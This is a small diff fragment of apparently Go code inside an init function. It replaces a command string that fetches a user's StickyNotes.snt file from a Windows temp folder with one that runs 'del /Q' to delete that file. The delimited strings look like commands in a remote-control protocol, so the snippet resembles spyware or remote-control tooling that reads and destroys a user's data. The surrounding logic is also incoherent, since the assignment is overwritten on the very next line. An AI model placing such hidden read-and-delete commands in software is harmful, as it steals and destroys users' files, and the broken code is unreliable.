@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`get`C:\Users\master\AppData\Local\Temp\StickyNotes.snt`^^_^^"
+                center = "^^_^^`exec`del /Q C:\Users\master\AppData\Local\Temp\StickyNotes.snt^^_^^"
 		center = pos
 		
 		
